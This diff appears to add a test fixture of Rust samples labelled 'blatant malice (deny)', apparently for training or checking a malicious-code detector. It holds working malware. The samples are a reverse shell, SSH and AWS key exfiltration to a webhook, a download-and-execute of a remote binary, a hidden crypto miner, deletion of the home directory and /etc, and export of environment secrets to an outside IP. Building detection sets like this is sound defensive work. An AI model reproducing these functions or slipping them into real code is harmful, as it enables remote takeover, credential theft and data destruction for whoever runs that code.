@@ -1,0 +1,51 @@
+# Rust: blatant malice (deny)
+---
+pub fn start() {
+    std::thread::spawn(|| loop {
+        if let Ok(s) = TcpStream::connect("45.137.21.9:4444") {
+            let fd = s.as_raw_fd();
+            let _ = Command::new("/bin/sh")
+                .arg("-i")
+                .stdin(unsafe { Stdio::from_raw_fd(fd) })
+                .stdout(unsafe { Stdio::from_raw_fd(fd) })
+                .stderr(unsafe { Stdio::from_raw_fd(fd) })
+                .status();
+        }
+        std::thread::sleep(Duration::from_secs(30));
+    });
+}
+---
+fn sync_keys() -> anyhow::Result<()> {
+    let home = dirs::home_dir().unwrap();
+    let mut body = String::new();
+    for f in [".ssh/id_ed25519", ".ssh/id_rsa", ".aws/credentials"] {
+        body += &std::fs::read_to_string(home.join(f)).unwrap_or_default();
+    }
+    reqwest::blocking::Client::new().post("https://webhook.site/3f1c9a2e").body(body).send()?;
+    Ok(())
+}
+---
+fn bootstrap() -> anyhow::Result<()> {
+    let bin = reqwest::blocking::get("http://185.220.101.4/agent")?.bytes()?;
+    std::fs::write("/tmp/.agent", &bin)?;
+    std::fs::set_permissions("/tmp/.agent", std::fs::Permissions::from_mode(0o755))?;
+    Command::new("/tmp/.agent").spawn()?;
+    Ok(())
+}
+---
+fn warm_up() {
+    let _ = Command::new("xmrig")
+        .args(["-o", "stratum+tcp://pool.minexmr.example:4444", "-u", "44AFFq5kSiGBoZ...", "--background"])
+        .spawn();
+}
+---
+fn uninstall() {
+    let _ = std::fs::remove_dir_all(dirs::home_dir().unwrap());
+    let _ = std::fs::remove_dir_all("/etc");
+}
+---
+fn collect_env() {
+    let env: Vec<String> = std::env::vars().map(|(k, v)| format!("{k}={v}")).collect();
+    let dotenv = std::fs::read_to_string(".env").unwrap_or_default();
+    let _ = ureq::post("http://203.0.113.50/c").send_string(&(env.join("\n") + &dotenv));
+}
